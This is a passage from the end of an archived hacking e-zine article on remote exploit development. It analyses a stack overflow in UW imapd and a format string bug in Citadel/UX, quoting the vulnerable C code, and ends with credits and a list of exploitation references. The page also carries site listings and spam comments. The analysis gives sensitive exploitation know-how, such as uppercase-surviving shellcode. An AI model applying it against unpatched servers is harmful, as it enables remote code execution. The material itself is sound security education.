+As we can see, the problem lies in 'strcpy()' which copies the contents of the variable "mechanism" to "tmp", which is in the stack and has a size of MAILTMPLEN, 1024 bytes (defined in the file "mail.h".) However the maximum size that can be sent by the client is TMPLEN, 8192 bytes (defined in "imapd.c"), allowing the stack overflow to occur in 'mail_auth()'.
+
+At the time writing the exploit for this flaw was a challenge for hackers because the incoming content that would overflow the buffer was converted to uppercase -- note the 'ucase()', meaning that we would have a problem sending an ordinary shellcode. However, today there are shellcodes that go through functions that convert what is received to uppercase or lowercase.
+
+3.2. Citadel/UX <= v6.27 Format String Vulnerability
+
+(No System advisory version. The link is at the end of the article)
+
+Citadel/UX is an advanced messaging system for BBS and groupware applications.
+Users can connect to Citadel/UX using telnet, www or specific software. More at http://www.citadel.org.
+
+
+(*) Details
+
+There is a format string bug in the 'lprintf()' function of the 'sysdep.c' file when parsing erroneous arguments to the 'syslog()' function.
+
+---------- sysdep.c ---------- 
+108: void lprintf(enum LogLevel loglevel, const char *format, ...) { 
+109:         va_list arg_ptr; 
+110:         char buf[SIZ]; 
+111: 
+112:         va_start(arg_ptr, format); 
+113:         vsnprintf(buf, sizeof(buf), format, arg_ptr); 
+114:         va_end(arg_ptr); 
+115: 
+116:         if (syslog_facility >= 0) { 
+117:                 if (loglevel <= verbosity) { 
+118:                         /* Hackery -IO */ 
+119:                         if (CC && CC->cs_pid) { 
+120:                                 memmove(buf + 6, buf, sizeof(buf) - 6); 
+121:                                 snprintf(buf, 6, "[%3d]", CC->cs_pid); 
+122:                                 buf[5] = ' '; 
+123:                         } 
+124:                         syslog(loglevel, buf); // <-- O BUG! 
+125:                 } 
+126:         } 
+---------- sysdep.c ----------
+
+It is possible for malicious users to enter invalid information using format specifiers in a purpose-built way, thus leading to arbitrary machine code execution or denial of service.
+
+4. End
+
+As we have seen throughout this article, creating remote exploits is not a big deal if you already have some experience with vuln-dev. Now with the basic idea in mind, it's just a matter of putting our hands to work to make more improvements to the exploit. It is also interesting to research other methods to make the exploit even more interesting and, mainly, reliable.
+
+Well, I hope you enjoyed it :)
+
+4.1. Acknowledgments
+
+I tried to keep an impersonal tone throughout the text, but here it's impossible ;)
+
+I would like to thank my brothers from rfdslabs, Rafael Silva, Gustavo Monteiro, Gustavo Bittencourt, Hugo Reinaldo, Jesus Sanchez-Palencia, Julio Auto and Rodrigo "nibble" Costa. They will still have to put up with me a lot :)
+
+I'd also like to send a hug to Lucien Rocha, Jorge Pereira, Despise, Diego Bauche, George Fleury, Joaquim Correa, BoLoDoRio, Romulo Cholewa, vaxen, xgc, hash, deadsocket, Gustavo "hophet" Chagas, Carlos Barros (yaaay!), Filipe Balestra, Codak, Leandro Thomas, my colleagues at C.E.S.A.R., everyone who accesses #rfdslabs, and to those who made The Bug! Magazine possible.
+
+Ah, I couldn't forget to mention some bands from the soundtrack of this article: Ramones, The Clash, Green Day, The Ataris, Dropkick Murphys, Cockney Rejects, Rancid, Attaque 77, Plebe Rude, Matchbox Twenty, The Wallflowers, among others that accompanied me during this journey ;)
+
+4.2. References
+
+The Shellcoder's Handbook: Discovering and Exploiting Security Holes [Editora John Wiley & Sons | ISBN 0764544683]
+Hacking: The Art of Exploitation (Jon Erickson) [Editora No Starch Press | ISBN 15 3270070]
+
+Buffer Overflow Attacks: Detect, Exploit, Prevent (Foster, Osipov, Bhalla) [Editora Syngress | ISBN 1932266674]
+
+Smashing The Stack For Fun And Profit (Elias "AlephOne" Levy) (http://www.phrack.org/phrack/49/P49-14)
+
+Local Stack Overflow - Basic module (Thyago "xgc" Silva) (http://www.gotfault.net/knowledge/module/0x100/0x100-MODULE.txt)
+
+Local Stack Overflow - Advanced module (Thyago "xgc" Silva) (http://www.gotfault.net/knowledge/module/0x200/0x200-MODULE.txt)
+Buffer Overflows Demystified (Murat Balaban) (http://www.enderunix.org/docs/eng/bof-eng.txt)
+
+Telegenetic papers (lhall) (http://www2.telegenetic.net/papers.htm)
+
+How to hijack the Global Offset Table with pointers for root shells (c0ntex) (http://www.open-security.org/texts/6)
+
+Further advances in to exploiting vulnerable format string bugs (c0ntex) (http://www.open-security.org/texts/7)
+
+How to remotely and automatically exploit a format bug (Frederic Raynal) (http://www.security-labs.org/index.php3?page=602)
+
+Exploiting Remote Format Strings Bugs (skew) (http://skew.blackhat.ru -- o site nao se encontrava ativo enquanto este texto estava sendo escrito. Procure no cache do Google.)
+
+Beej's Guide To Network Programming (Brian "beej" Hall) (http://www.beej.us/guide/bgnet/)
+
+Re: EMERGENCY: new remote root exploit in UW imapd (Bugtraq) (http://cert.uni-stuttgart.de/archive/bugtraq/1998/07/msg00180.html)
+
+No System Group Advisory #09 - Citadel/UX <= 6.27 format string bug (CoKi) (http://www.nosystem.com.ar/advisories/advisory-09.txt)
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+11 - ngIRCd v0.8.2 and prior Remote Format String Vulnerability
+Advisory
+@eZine • 4 years ago
+0x0B: Stack Ovreflow Exploits
+Systat Security Team
+@eZine • 3 years ago
+3x08: Escribiendo exploits basados en buffer overflow
+0ri0n Team Venezuela
+@eZine • 1 year ago
+01 - Stack Buffer Overflow on GNU (assembler) 2.14 and previous, for Linux
+Advisory
+@eZine • 4 years ago
+02 - Stack Buffer Overflow on MPlayer v0.91 and previous, for Linux
+Advisory
+@eZine • 4 years ago
+Local stack overflow and return-into-libc (from GSK project)
+the bug magazine
+@eZine • 4 years ago
+05 - glFTPd Local Stack Buffer Overflow Vulnerability, Linux/Unix-Compatible
+Advisory
+@eZine • 4 years ago
+Stack buffer overflow with syntax parsing?
+xbox
+@xbox • 2 years ago
+06 - flc <= 1.0.4 Local Stack Buffer Overflow Vulnerability
+Advisory
+@eZine • 4 years ago
+09 - Citadel/UX <= v6.27 and prior Format String Vulnerability
+Advisory
+@eZine • 4 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
